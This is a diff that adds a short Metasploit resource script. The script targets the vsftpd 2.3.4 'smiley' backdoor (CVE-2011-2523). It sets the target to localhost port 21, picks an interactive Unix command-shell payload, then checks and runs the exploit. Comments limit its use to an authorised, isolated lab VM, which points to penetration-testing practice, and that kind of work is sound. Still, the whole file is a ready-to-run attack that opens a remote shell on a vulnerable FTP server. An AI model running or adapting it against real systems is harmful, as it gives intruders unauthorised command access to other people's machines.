@@ -1,0 +1,8 @@
+# CVE-2011-2523 — vsftpd 2.3.4 smiley backdoor. AUTHORISED, ISOLATED TARGET ONLY.
+# Confirm RHOSTS and that the target is the assigned VM before running.
+use exploit/unix/ftp/vsftpd_234_backdoor
+set RHOSTS 127.0.0.1
+set RPORT 21
+set PAYLOAD cmd/unix/interact
+check
+run
